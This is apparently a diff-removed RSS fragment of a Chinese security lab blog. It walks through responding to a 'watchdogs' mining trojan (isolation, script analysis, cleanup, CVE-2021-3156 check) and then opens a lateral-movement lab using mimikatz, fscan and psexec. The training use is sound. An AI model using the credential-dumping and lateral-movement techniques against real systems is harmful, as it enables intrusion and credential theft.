-        <img src="/images/emergency/em-b19845d7f3b2.webp"
-             alt="挖矿木马应急实验：2.处置措施。 配图 14"
-             
-             loading="lazy" decoding="async" width="1440" height="514"/>
-    </a>
-</div>
-</p>
-<p>打开防火墙别名配置页面</p>
-<p>在弹出的新页面，填写如下配置</p>
-<p>名称：watchdogs</p>
-<p>描述：失陷主机</p>
-<p>类型：主机</p>
-<p>IP或FQDN：172.16.12.3（填写失陷主机的IP或网段）</p>
-<p>点击【保存】按钮</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/emergency/em-80cbe86abbb1.webp">
-        <img src="/images/emergency/em-80cbe86abbb1.webp"
-             alt="挖矿木马应急实验：2.处置措施。 配图 15"
-             
-             loading="lazy" decoding="async" width="1440" height="809"/>
-    </a>
-</div>
-</p>
-<p>新建一个别名</p>
-<p>完成配置后，点击【应用更改】按钮，使配置生效。</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/emergency/em-4cf65e7e145b.webp">
-        <img src="/images/emergency/em-4cf65e7e145b.webp"
-             alt="64ed91065d42d"
-             
-             loading="lazy" decoding="async" width="1283" height="526"/>
-    </a>
-</div>
-</p>
-<p>应用更改使配置生效</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/emergency/em-2960770f3cc5.webp">
-        <img src="/images/emergency/em-2960770f3cc5.webp"
-             alt="挖矿木马应急实验：2.处置措施。 配图 17"
-             
-             loading="lazy" decoding="async" width="1440" height="646"/>
-    </a>
-</div>
-</p>
-<p>应用生效完成</p>
-<p>新建安全策略：单击【防火墙】→【规则策略】→【DMZ】菜单，点击【添加】按钮。</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/emergency/em-c7cfb0bc047b.webp">
-        <img src="/images/emergency/em-c7cfb0bc047b.webp"
-             alt="挖矿木马应急实验：2.处置措施。 配图 18"
-             
-             loading="lazy" decoding="async" width="1440" height="568"/>
-    </a>
-</div>
-</p>
-<p>转到规则配置页面</p>
-<p>编辑安全策略：动作为阻止，协议选择any，源地址选择刚创建的地址表watchdogs，目的地址/地区为any。其规则为，当沦陷主机访问任意主机时，将被阻止通信。</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/emergency/em-1fc902f00a7c.webp">
-        <img src="/images/emergency/em-1fc902f00a7c.webp"
-             alt="挖矿木马应急实验：2.处置措施。 配图 19"
-             
-             loading="lazy" decoding="async" width="1440" height="804"/>
-    </a>
-</div>
-</p>
-<p>新建防火墙规则</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/emergency/em-5a7e7e5a14fe.webp">
-        <img src="/images/emergency/em-5a7e7e5a14fe.webp"
-             alt="挖矿木马应急实验：2.处置措施。 配图 20"
-             
-             loading="lazy" decoding="async" width="1440" height="707"/>
-    </a>
-</div>
-</p>
-<p>新建防火墙规则</p>
-<p>点击【应用更改】，此时凡是watchdogs列表中包含的主机，均已被隔离，失陷主机若访问其它主机将会被阻断。</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/emergency/em-58ffbd968d6f.webp">
-        <img src="/images/emergency/em-58ffbd968d6f.webp"
-             alt="挖矿木马应急实验：2.处置措施。 配图 21"
-             
-             loading="lazy" decoding="async" width="1440" height="345"/>
-    </a>
-</div>
-</p>
-<p>应用更改使配置生效</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/emergency/em-1df6b1534cc8.webp">
-        <img src="/images/emergency/em-1df6b1534cc8.webp"
-             alt="挖矿木马应急实验：2.处置措施。 配图 22"
-             
-             loading="lazy" decoding="async" width="1440" height="661"/>
-    </a>
-</div>
-</p>
-<p>应用生效完成</p>
-<p>同上方法新建一条安全策略，动作为允许，协议选择any，源地址选择刚创建的地址表watchdogs，目的地址/地区选择LAN net。其规则为，允许失陷主机访问LAN区域中的任意主机。</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/emergency/em-4259c6767597.webp">
-        <img src="/images/emergency/em-4259c6767597.webp"
-             alt="挖矿木马应急实验：2.处置措施。 配图 23"
-             
-             loading="lazy" decoding="async" width="1440" height="809"/>
-    </a>
-</div>
-</p>
-<p>新建防火墙规则</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/emergency/em-d90d925985cd.webp">
-        <img src="/images/emergency/em-d90d925985cd.webp"
-             alt="挖矿木马应急实验：2.处置措施。 配图 24"
-             
-             loading="lazy" decoding="async" width="1440" height="704"/>
-    </a>
-</div>
-</p>
-<p>新建防火墙规则</p>
-<p>点击【应用更改】使策略生效，以上两条策略配置完成后，失陷主机将被允许访问LAN区的主机，但无法访问其他主机。</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/emergency/em-72dbd926745b.webp">
-        <img src="/images/emergency/em-72dbd926745b.webp"
-             alt="64ed92e8a5588"
-             
-             loading="lazy" decoding="async" width="1275" height="609"/>
-    </a>
-</div>
-</p>
-<p>应用更改使配置生效</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/emergency/em-52a3ef7f22b5.webp">
-        <img src="/images/emergency/em-52a3ef7f22b5.webp"
-             alt="挖矿木马应急实验：2.处置措施。 配图 26"
-             
-             loading="lazy" decoding="async" width="1440" height="776"/>
-    </a>
-</div>
-</p>
-<p>应用生效完成</p>
-<p>若主机存在重要对外业务，则可以根据挖矿木马的网络行为进行端口封堵，配置类似，这里不再多做介绍。</p>
-<h3 id="3挖矿木马分析">3.挖矿木马分析。</h3><p>登录Admin_A终端，如下图所示所示通过浏览器访问定时脚本中的链接，sByq0rym脚本功能为访问并运行tqJjUD9d脚本。</p>
-<p>sByq0rym脚本</p>
-<p>通过浏览器访问tqJjUD9d脚本，如下图所示，所示内容经base64处理。</p>
-<p>tqJjUDd 解密前</p>
-<p>如下图所示通过浏览器控制台（键盘按键F12调出）中的console标签页运行atob(“加密内容”)进行Base64解密。</p>
-<p>tqJjUDd解密</p>
-<p>解密后，通过分析脚本内容，了解到其功能有以下几点：
-加载环境变量，设置定时任务，清除其它挖矿程序。</p>
-<p>清除其它挖矿程序</p>
-<p>取消文件特殊权限，删除系统文件。</p>
-<p>删除系统文件</p>
-<p>判断系统类型并下载相应的挖矿程序。</p>
-<p>下载挖矿程序</p>
-<p>清空日志记录。</p>
-<p>清空日志</p>
-<p>分析挖矿木马网络行为：若企业内部未部署态势感知等安全产品，可通过tcpdump抓取主机流量并保存。之后通过wireshark或其它流量分析工具进行分析。</p>
-<p>Admin_A终端通过浏览器访问天眼分析平台，并输入账号密码进行登录。</p>
-<p>登录天眼分析设备</p>
-<p>单击【分析中心】→【日志检索】菜单，单击向下箭头按钮选择【高级模式】，【索引类型】勾选【网络日志】，告警日志一般为设备根据一定的规则筛选出来的，所包含的日志并不全，所以此处选择网络日志。</p>
-<p>选择日志范围</p>
-<p>选择完日志类型后，进行时间范围的确定，前面已确定首次访问矿池的时间，在此基础上左右各扩大一定范围即可，如下图所示在【日历】中选择时间，单击【搜索】按钮。</p>
-<p>筛选时间范围</p>
-<p>如下图所示在3月26日到3月30日间共有30w左右的日志记录。</p>
-<p>日志数量</p>
-<p>以OA主机为源地址，查看其在中木马后进行了哪些网络行为。如下图所示通过命令进行筛选，在此期间其总共产生14w日志记录。</p>
-<p>OA日志</p>
-<p>如下图所示增加筛选条件，以矿池主机（Kali）为目的地址，查看OA与其之间的网络行为。在此期间共产生2000左右的日志记录。</p>
-<p>OA与矿池间的通信行为</p>
-<p>如下图所示OA访问矿池地址，进行挖矿。</p>
-<p>访问矿池地址</p>
-<p>OA除了连接矿池地址外，还通过访问ident.me获取外网ip地址。</p>
-<p>获取OA外网地址</p>
-<p>获取外网地址后，主动发起对外/内网22/6379等端口链接请求，并进行测试是否可利用，分别为B公司遭遇攻击、A公司外网ip遭遇攻击和OA尝试ssh登录内网主机。</p>
-<p>B公司遭遇攻击</p>
-<p>A公司外网ip遭遇攻击</p>
-<p>尝试ssh登录内网主机</p>
-<h3 id="4使用天擎查杀挖矿木马天擎控制中心需连接互联网">4.使用天擎查杀挖矿木马(天擎控制中心需连接互联网)</h3><p>由于本节任务需联网状态完成，考虑存在未联网情况，因此环境为已创建并满足后续操作状态，可直接跳转到后续木马查杀中的系统排查步骤，不影响实验结果。</p>
-<p>若操作时环境可以联网，则可以继续操作，不影响实验结果。</p>
-<p>登录Admin_A终端浏览器访问天擎控制中心https://10.10.10.1:28443，输入账户名admin密码Qwer@1234后登录。</p>
-<p>登录天擎</p>
-<p>获取客户端安装链接：单击【终端管理】→【终端部署】→【在线部署】→【预览】，根据弹出的新窗口，获取到下载客户端链接为：https://10.10.10.1:19345/about/download如下图所示。</p>
-<p>获取客户端安装链接</p>
-<p>登录OA_A(172.16.12.3)终端，单击【未列出？】，输入账户：root；密码：123456，鼠标右键【打开终端】，在命令行对话框中输入firefox命令，打开firefox浏览器。输入：https://10.10.10.1:19345/about/download下载链接，单击【LinuxServerDownload】下载安装脚本文件。如下图所示。</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/emergency/em-16b7e2492edd.webp">
-        <img src="/images/emergency/em-16b7e2492edd.webp"
-             alt="挖矿木马应急实验：4.使用天擎查杀挖矿木马(天擎控制中心需连接互联网) 配图 27"
-             
-             loading="lazy" decoding="async" width="1440" height="839"/>
-    </a>
-</div>
-</p>
-<p>下载Linux安装脚本</p>
-<p>打开新的终端命令行窗口，进入【下载】目录，查看刚刚下载的安装脚本，然后使用chmod +x +文件名称，对安装脚本文件赋予可执行权限。</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/emergency/em-8ceadcd5c98a.webp">
-        <img src="/images/emergency/em-8ceadcd5c98a.webp"
-             alt="挖矿木马应急实验：4.使用天擎查杀挖矿木马(天擎控制中心需连接互联网) 配图 28"
-             
-             loading="lazy" decoding="async" width="1440" height="282"/>
-    </a>
-</div>
-</p>
-<p>赋予安装脚本可执行权限</p>
-<p>由于此时OA_A终端已存在watchdogs挖矿木马程序，在安装天擎客户端之前需要将watchdogs和ksoftirqds进程结束掉，否则天擎客户端将无法启动。需要用到/opt/目录下的busybox工具，此时同样赋予busybox可执行权限。如下图所示。</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/emergency/em-08c53538df92.webp">
-        <img src="/images/emergency/em-08c53538df92.webp"
-             alt="挖矿木马应急实验：4.使用天擎查杀挖矿木马(天擎控制中心需连接互联网) 配图 29"
-             
-             loading="lazy" decoding="async" width="796" height="136"/>
-    </a>
-</div>
-</p>
-<p>赋予busybox可执行权限</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/emergency/em-eaac12c96182.webp">
-        <img src="/images/emergency/em-eaac12c96182.webp"
-             alt="挖矿木马应急实验：4.使用天擎查杀挖矿木马(天擎控制中心需连接互联网) 配图 30"
-             
-             loading="lazy" decoding="async" width="943" height="292"/>
-    </a>
-</div>
-</p>
-<p>使用busybox查看进程并使用kill结束进程</p>
-<p>进入【下载】目录，运行安装脚本，然后选择2，使用rpm安装包。如下图所示。</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/emergency/em-b7d4e58788f0.webp">
-        <img src="/images/emergency/em-b7d4e58788f0.webp"
-             alt="挖矿木马应急实验：4.使用天擎查杀挖矿木马(天擎控制中心需连接互联网) 配图 31"
-             
-             loading="lazy" decoding="async" width="1440" height="112"/>
-    </a>
-</div>
-</p>
-<p>运行安装脚本</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/emergency/em-7f38f53f1dad.webp">
-        <img src="/images/emergency/em-7f38f53f1dad.webp"
-             alt="挖矿木马应急实验：4.使用天擎查杀挖矿木马(天擎控制中心需连接互联网) 配图 32"
-             
-             loading="lazy" decoding="async" width="1440" height="317"/>
-    </a>
-</div>
-</p>
-<p>选择2rpm安装包</p>
-<p>预计5-10分钟，会出现安装完成提示，安装完成后，使用service serviceqaxsafe status命令对服务状态进行查看。</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/emergency/em-fd4e006d9715.webp">
-        <img src="/images/emergency/em-fd4e006d9715.webp"
-             alt="挖矿木马应急实验：4.使用天擎查杀挖矿木马(天擎控制中心需连接互联网) 配图 33"
-             
-             loading="lazy" decoding="async" width="1440" height="617"/>
-    </a>
-</div>
-</p>
-<p>安装完成</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/emergency/em-51c59f6f13e5.webp">
-        <img src="/images/emergency/em-51c59f6f13e5.webp"
-             alt="挖矿木马应急实验：4.使用天擎查杀挖矿木马(天擎控制中心需连接互联网) 配图 34"
-             
-             loading="lazy" decoding="async" width="847" height="141"/>
-    </a>
-</div>
-</p>
-<p>服务成功运行</p>
-<p>登录天擎_A(10.10.10.1)终端，开启天擎控制的【以太网4】,使得天擎控制中心能够连接互联网，因天擎对挖矿木马查杀是通过连接互联网使用云查杀的。</p>
-<p>开启控制中心联网</p>
-<p>登录Admin_A终端浏览器访问天擎控制中心https://10.10.10.1:28443，输入账户名admin密码Qwer@1234后登录。单击【业务中心】→【病毒防护】→【病毒概况】，勾选Linux客户端，单击【分发查杀任务】→【强力查杀】。如下图所示。</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/emergency/em-3dca5b811aa6.webp">
-        <img src="/images/emergency/em-3dca5b811aa6.webp"
-             alt="挖矿木马应急实验：4.使用天擎查杀挖矿木马(天擎控制中心需连接互联网) 配图 35"
-             
-             loading="lazy" decoding="async" width="1440" height="638"/>
-    </a>
-</div>
-</p>
-<p>勾选Linux终端</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/emergency/em-d50ac3565e61.webp">
-        <img src="/images/emergency/em-d50ac3565e61.webp"
-             alt="挖矿木马应急实验：4.使用天擎查杀挖矿木马(天擎控制中心需连接互联网) 配图 36"
-             
-             loading="lazy" decoding="async" width="1440" height="540"/>
-    </a>
-</div>
-</p>
-<p>选择强力查杀</p>
-<p>输入任务名称【Linux病毒查杀】，单击扫描类型下拉选择中，选择【自定义扫描】，在自定义扫描路径框中输入：/usr/sbin/.其他选项默认。最后单击【确认】按钮，启动对Linux客户端的/usr/sbin/目录的病毒扫描任务，在检测引擎选择：当发现病毒时：选择【由程序自动处理】。</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/emergency/em-6f11759cbd1a.webp">
-        <img src="/images/emergency/em-6f11759cbd1a.webp"
-             alt="挖矿木马应急实验：4.使用天擎查杀挖矿木马(天擎控制中心需连接互联网) 配图 37"
-             
-             loading="lazy" decoding="async" width="1440" height="753"/>
-    </a>
-</div>
-</p>
-<p>对Linux目录进行病毒扫描</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/emergency/em-a9044e230391.webp">
-        <img src="/images/emergency/em-a9044e230391.webp"
-             alt="挖矿木马应急实验：4.使用天擎查杀挖矿木马(天擎控制中心需连接互联网) 配图 38"
-             
-             loading="lazy" decoding="async" width="1371" height="475"/>
-    </a>
-</div>
-</p>
-<p>程序自动处理</p>
-<p>单击【终端管理】→【终端任务】→【查看结果】，可以查看当前任务的执行状态。</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/emergency/em-6288901f90ab.webp">
-        <img src="/images/emergency/em-6288901f90ab.webp"
-             alt="挖矿木马应急实验：4.使用天擎查杀挖矿木马(天擎控制中心需连接互联网) 配图 39"
-             
-             loading="lazy" decoding="async" width="1440" height="392"/>
-    </a>
-</div>
-</p>
-<p>单击【查看结果】</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/emergency/em-4e7feba0e8ee.webp">
-        <img src="/images/emergency/em-4e7feba0e8ee.webp"
-             alt="挖矿木马应急实验：4.使用天擎查杀挖矿木马(天擎控制中心需连接互联网) 配图 40"
-             
-             loading="lazy" decoding="async" width="1440" height="337"/>
-    </a>
-</div>
-</p>
-<p>查看任务情况</p>
-<p>当任务执行成功后，单击【业务中心】→【病毒防护】→【病毒概况】可查看到，在【发现病毒数】显示为1、【未处理病毒数】显示为0。说明通过病毒查杀的操作已发现挖矿木马并成功删除。如下图所示。</p>
-<p>发现病毒并处理成功</p>
-<p>登录OA_A(172.16.12.3)终端，执行命令并查看扫描日志。内容包含扫描开始与结束时间、扫描文件的数量与发现异常文件的数量、本次扫描用到的扫描引擎以及哪种引擎发现的异常文件等信息。</p>
-<div class="highlight"><div class="chroma">
-<table class="lntable"><tr><td class="lntd">
-<pre tabindex="0" class="chroma"><code><span class="lnt">1
-</span></code></pre></td>
-<td class="lntd">
-<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">cat /opt/qaxsafe/Log/scanlog/2023_03_17_15_21_24.log
-</span></span></code></pre></td></tr></table>
-</div>
-</div><p>客户端查杀日志</p>
-<p>木马程序被删，符合预期效果。之后进行系统排查彻底清除木马程序产生的遗留。</p>
-<h3 id="5手动清除木马文件">5.手动清除木马文件。</h3><p>通过排查了解到除可执行程序外，还有以下几点：
-开机启动项，执行如下命令查看。结果如下图所示。以挖矿木马文件名称为关键词，筛选文本与链接。发现除挖矿程序自身文件外，其它文件功能均为在系统启动时自启服务。(这里仅是为了实验效果用，进行了处理，在实际情况中，应进行按部就班的进行系统排查)。</p>
-<div class="highlight"><div class="chroma">
-<table class="lntable"><tr><td class="lntd">
-<pre tabindex="0" class="chroma"><code><span class="lnt">1
-</span></code></pre></td>
-<td class="lntd">
-<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">/opt/busybox find / -type f -name &#39;*watchdogs*&#39;
-</span></span></code></pre></td></tr></table>
-</div>
-</div><p>开机启动项</p>
-<p>定时计划
-带有恶意计划任务文件有以下三个文件，执行如下命令查看。结果如下图所示。</p>
-<div class="highlight"><div class="chroma">
-<table class="lntable"><tr><td class="lntd">
-<pre tabindex="0" class="chroma"><code><span class="lnt">1
-</span><span class="lnt">2
-</span></code></pre></td>
-<td class="lntd">
-<pre tabindex="0" class="chroma"><code class="language-gdscript3" data-lang="gdscript3"><span class="line"><span class="cl"><span class="n">cat</span> <span class="o">/</span><span class="k">var</span><span class="o">/</span><span class="n">spool</span><span class="o">/</span><span class="n">cron</span><span class="o">/</span><span class="n">crontabs</span><span class="o">/</span><span class="n">root</span>
-</span></span><span class="line"><span class="cl"><span class="n">cat</span> <span class="o">/</span><span class="k">var</span><span class="o">/</span><span class="n">spool</span><span class="o">/</span><span class="n">cron</span><span class="o">/</span><span class="n">root</span>
-</span></span></code></pre></td></tr></table>
-</div>
-</div><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/emergency/em-02ba63257988.webp">
-        <img src="/images/emergency/em-02ba63257988.webp"
-             alt="挖矿木马应急实验：5.手动清除木马文件。 配图 41"
-             
-             loading="lazy" decoding="async" width="1440" height="243"/>
-    </a>
-</div>
-</p>
-<p>计划任务</p>
-<p>恶意so库，执行如下命令查看。结果如下图所示。</p>
-<div class="highlight"><div class="chroma">
-<table class="lntable"><tr><td class="lntd">
-<pre tabindex="0" class="chroma"><code><span class="lnt">1
-</span><span class="lnt">2
-</span></code></pre></td>
-<td class="lntd">
-<pre tabindex="0" class="chroma"><code class="language-gdscript3" data-lang="gdscript3"><span class="line"><span class="cl"><span class="o">/</span><span class="n">opt</span><span class="o">/</span><span class="n">busybox</span> <span class="n">cat</span> <span class="o">/</span><span class="n">etc</span><span class="o">/</span><span class="n">ld</span><span class="o">.</span><span class="n">so</span><span class="o">.</span><span class="n">preload</span>
-</span></span><span class="line"><span class="cl"><span class="o">/</span><span class="n">opt</span><span class="o">/</span><span class="n">busybox</span> <span class="n">ls</span> <span class="o">/</span><span class="n">usr</span><span class="o">/</span><span class="n">local</span><span class="o">/</span><span class="n">lib</span><span class="o">/</span><span class="n">libioset</span><span class="o">.</span><span class="n">so</span>
-</span></span></code></pre></td></tr></table>
-</div>
-</div><p>恶意so库</p>
-<p>在清除木马遗留问题中，若是操作过慢，病毒会利用已加载的动态链接库恢复感染，因此通过编写清除脚本进行清除。执行如下命令运行脚本。脚本执行后，重启主机。因挖矿程序创建的文件或进程存在逻辑性，所以在执行脚本清除时，因前面相关文件已清除或进程已停止，造成后续脚本命令无法获取到参数值，所以报错信息可以忽略，无影响。</p>
-<div class="highlight"><div class="chroma">
-<table class="lntable"><tr><td class="lntd">
-<pre tabindex="0" class="chroma"><code><span class="lnt">1
-</span><span class="lnt">2
-</span><span class="lnt">3
-</span><span class="lnt">4
-</span></code></pre></td>
-<td class="lntd">
-<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">chmod a+x /opt/check
-</span></span><span class="line"><span class="cl">cp /opt/busybox /sbin/
-</span></span><span class="line"><span class="cl">bash /opt/check
-</span></span><span class="line"><span class="cl">reboot
-</span></span></code></pre></td></tr></table>
-</div>
-</div><p>运行脚本</p>
-<p>执行如下命令，取消计划任务文件的特权，通过一段时间观察是否有异常任务写入验证清除是否成功。清除成功如下图所示计划任务为空。</p>
-<div class="highlight"><div class="chroma">
-<table class="lntable"><tr><td class="lntd">
-<pre tabindex="0" class="chroma"><code><span class="lnt">1
-</span><span class="lnt">2
-</span><span class="lnt">3
-</span><span class="lnt">4
-</span></code></pre></td>
-<td class="lntd">
-<pre tabindex="0" class="chroma"><code class="language-gdscript3" data-lang="gdscript3"><span class="line"><span class="cl"><span class="n">busybox</span> <span class="n">chattr</span> <span class="o">-</span><span class="n">i</span> <span class="o">/</span><span class="n">etc</span><span class="o">/</span><span class="n">cron</span><span class="o">.</span><span class="n">d</span><span class="o">/</span><span class="n">root</span>
-</span></span><span class="line"><span class="cl"><span class="n">busybox</span> <span class="n">chattr</span> <span class="o">-</span><span class="n">i</span> <span class="o">/</span><span class="k">var</span><span class="o">/</span><span class="n">spool</span><span class="o">/</span><span class="n">cron</span><span class="o">/</span><span class="n">root</span>
-</span></span><span class="line"><span class="cl"><span class="n">busybox</span> <span class="n">chattr</span> <span class="o">-</span><span class="n">i</span> <span class="o">/</span><span class="k">var</span><span class="o">/</span><span class="n">spool</span><span class="o">/</span><span class="n">cron</span><span class="o">/</span><span class="n">crontabs</span><span class="o">/</span><span class="n">root</span>
-</span></span><span class="line"><span class="cl"><span class="n">crontab</span> <span class="o">-</span><span class="n">l</span>
-</span></span></code></pre></td></tr></table>
-</div>
-</div><p>计划任务为空</p>
-<p>如果没有成功，重复执行整个查杀过程（重复执行脚本），尽量在短时间内完成所有操作并重启。</p>
-<p>清除后通过top、vmstat命令查看系统状态，已恢复正常。</p>
-<div class="highlight"><div class="chroma">
-<table class="lntable"><tr><td class="lntd">
-<pre tabindex="0" class="chroma"><code><span class="lnt">1
-</span><span class="lnt">2
-</span></code></pre></td>
-<td class="lntd">
-<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">top
-</span></span><span class="line"><span class="cl">vmstat 5 10
-</span></span></code></pre></td></tr></table>
-</div>
-</div><p>系统状态</p>
-<h3 id="6系统漏洞扫描">6.系统漏洞扫描。</h3><p>切换到Admin_A终端，访问漏扫管理页面https://10.10.10.4:9392(以实际ip为准)，输入账号admin密码admin并登录。</p>
-<p>用户登录</p>
-<p>在创建扫描任务前，先配置其它信息，当然这些步骤也可以在创建任务时一同进行创建。</p>
-<p>首先创建登录凭证。</p>
-<p>创建登录凭证</p>
-<p>点击带有五角星的方框，创建OA登录凭证：输入基本信息【Name】为OA-Cre，【Username】为root，【Password】为123456；点击Save完成创建。</p>
-<p>填写用户信息</p>
-<p>创建主机列表。</p>
-<p>创建扫描目标</p>
-<p>同样点击带有五角星的方框，创建并配置扫描目标信息：【Name】为OA_Host，因本次是针对性扫描，所以【Hosts】选择Manual输入OA主机ip 172.16.12.3， 若有多个主机要进行扫描时，可以通过配置【Hosts】从列表中进行导入多个主机ip，在【Credentials for authenticated checks】登录凭证中选择以SSH方式登录，选择之前创建的OA-Cre。点击【Save】保存。</p>
-<p>填写目标信息</p>
-<p>在【任务中心】–【新建任务】中，可以创建的扫描类型有系统扫描、web扫描、数据库检测、以及口令采集等方式，一般仅会在业务首次上线时进行全部的扫描。</p>
-<p>创建扫描任务：首先点击【Scans】–【Tasks】进入扫描任务列表。</p>
-<p>进入扫描任务列表</p>
-<p>将鼠标移动到带有五角星的方框上，之后在展示栏中点击【New Task】常见新的扫描任务。</p>
-<p>新建扫描任务</p>
-<p>在【Name】字段配置扫描任务名称为OA漏扫，之后在【Scan Targets】字段后面点击【▽】，选择配置好的OA_Host，其它信息默认（这里需注意一点，【Min QoD】表示告警的最低权重值，在扫描漏洞列表中，若扫出的漏洞权重值低于当前配置的数值，则会被过滤不显示，该值可以后期更改），最后点击【Save】进行保存。</p>
-<p>填写扫描信息</p>
-<p>保存后，可以在扫描任务列表中看到刚创建的扫描任务。点击任务名称后面的【Actions】中的【Start】开启扫描。</p>
-<p>开始扫描</p>
-<p>点击【Status】中的进度条，可以看到具体扫描信息。</p>
-<p>扫描状态</p>
-<p>扫描详情</p>
-<p>扫描结束后，点击图中下载图标下载报告。</p>
-<p>下载报告</p>
-<p>选择导出格式为PDF，点击ok默认下载。</p>
-<p>选择报告格式</p>
-<p>查看扫描报告，扫描报告首页介绍了报告基础信息，如扫描时间、扫描任务名称等信息。</p>
-<p>报告简介</p>
-<p>简介之后是报告自动目录索引，可以看到共分为两个板块。</p>
-<p>报告目录</p>
-<p>第一个板块为资产漏洞概述，主要记录了扫描对象的漏洞分布情况、账户认证等信息。在漏洞分布情况中，可以了解到中高低漏洞具体数值，以及在本次扫描中共有475个风险点，根据规则筛选后本报告仅有161个漏洞详情，筛选规则为不包含Log/Debug信息并且权值低于70不记录。</p>
-<p>报告内容概述</p>
-<p>第二个板块记录了漏洞详细信息，包括：漏洞概述、影响版本、解决方案。</p>
-<p>在漏洞详情中，根据漏洞的风险等级依次排列，作为安全人员，应重点关注此栏信息，通过查看漏洞具体信息，并进行测试判断漏洞是否真实存在，而非漏扫误报。比如此处漏洞编号为CVE-2021-3156，根据搜索引擎或第三方漏洞平台了解此编号为本地提权漏洞，验证方式通过非root账户登录系统执行命令<code>sudoedit –s /</code>查看返回结果，若为<code>sudoedit:</code>开头则表示存在该漏洞。</p>
-<p>漏洞详情</p>
-<p>漏洞验证，通过命令结果确定当前系统存在CVE-2021-3156提权漏洞。</p>
-<p>验证漏洞</p>
-<h2 id="实验结果">【实验结果】</h2><ol>
-<li>通过定位恶意文件，确定挖矿木马程序。</li>
-<li>通过临时处置措施，抑制感染范围的扩张。</li>
-<li>通过脚本与网络日志分析，做到初步了解挖矿木马的行为。</li>
-<li>通过天擎，清除挖矿木马程序。</li>
-<li>利用漏扫发现风险点。</li>
-</ol>
-<h2 id="实验思考">【实验思考】</h2><ol>
-<li>请说明钱包地址是多少？</li>
-</ol>
-]]></content:encoded>
-    </item>
-    <item>
-      <title>横向渗透</title>
-      <link>https://yuexuan521.github.io/zh/posts/%E6%A8%AA%E5%90%91%E6%B8%97%E9%80%8F/</link>
-      <pubDate>Thu, 22 Oct 2026 09:00:00 +0800</pubDate>
-      <guid>https://yuexuan521.github.io/zh/posts/%E6%A8%AA%E5%90%91%E6%B8%97%E9%80%8F/</guid>
-      <description>通过使用mimikatz工具破解本地用户rdp保存的凭据、fscan工具得知目标主机开放的三个端口，利用wmic和psexec工具可远程进行shell管理。</description>
-      <content:encoded><![CDATA[<h2 id="实验目的">【实验目的】</h2><p>通过使用mimikatz工具破解本地用户rdp保存的凭据、fscan工具得知目标主机开放的三个端口，利用wmic和psexec工具可远程进行shell管理。</p>
-<h2 id="知识点">【知识点】</h2><p>横向渗透</p>
-<h2 id="实验原理">【实验原理】</h2><p>Mimikatz是一款功能强大的轻量级调试神器，通过它你可以提升进程权限注入进程读取进程内存，当然他最大的亮点就是他可以直接从Isass.exe进程中获取当前登录系统用户名的密码。
-Isass是微软Windows系统的安全机制，它主要用于本地安全和登陆策略，通常我们在登陆系统时输入密码之后，密码便会储存在lsass内存中，经过其wdigest和tspkg两个模块调用后，对其使用可逆的算法进行加密并存储在内存之中。
-而Mimikatz正是通过对Isass逆算获取到明文密码，也就是说只要你不重启电脑，就可以通过他获取到登陆密码，只限当前登陆系统。</p>
-<p>fscan 是一款内网综合扫描工具,方便一键自动化、全方位漏扫扫描。支持主机存活探测、端口扫描、常见服务的爆破、ms17010、redis 批量写公钥等。
-PsTools是Sysinternals Suite中一款排名靠前的一个安全管理工具套件。现在被微软收购。目前pstools中含各式各样的小工具。psexec是微软官方pstools中的工具。
-Impacket是用于处理网络协议的Python类的集合。Impacket专注于提供对数据包的简单编程访问，以及协议实现本身的某些协议（例如SMB1-3和MSRPC）。而Impacket工具集的WmicExec，WmicExec编译后为exe。</p>
-<h2 id="软件工具">【软件工具】</h2><ul>
-<li>服务器：Windows Server 2008 1台；防火墙 1台；Centos 7 1台；Windows 10 3台；Windows 2016 1台；</li>
-<li>交换机/路由：交换机 4台；路由器 1台；</li>
-<li>软件：frp；SocksCap64；mimikatz；fscan；Pstools；WmicExec；</li>
-</ul>
-<h2 id="实验拓扑">【实验拓扑】</h2><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-7d7c51a3ddaf.webp">
-        <img src="/images/security/sec-7d7c51a3ddaf.webp"
-             alt="横向渗透：【实验拓扑】 配图 1"
-             
-             loading="eager" decoding="async" fetchpriority="high" width="1098" height="712"/>
-    </a>
-</div>
-</p>
-<h2 id="实验预期">【实验预期】</h2><p>1.利用frp代理建立二级隧道
-2.利用mimikatz破解本地RDP保存凭据
-3.目标主机端口扫描
-4.利用WMI横向渗透
-5.利用PsExec工具横向渗透</p>
